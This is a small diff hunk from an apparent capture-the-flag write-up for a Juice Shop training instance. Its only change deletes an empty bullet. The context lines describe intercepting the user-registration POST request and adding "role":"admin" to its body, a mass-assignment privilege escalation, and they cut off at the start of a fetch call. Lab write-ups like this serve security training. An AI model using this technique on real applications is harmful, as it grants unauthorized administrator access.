@@ -7,7 +7,6 @@
 4. Submit the form and intercept the POST request to `/api/Users/` in Network tab
 5. Copy the request as fetch command
 6. Modify the request body to include `"role":"admin"` and email/password parameters:
-    - 
     ```javascript
     fetch("https://ctf.juice.cyber.epitest.eu/api/Users/", { "headers": {
     "accept": "application/json, text/plain, */*",
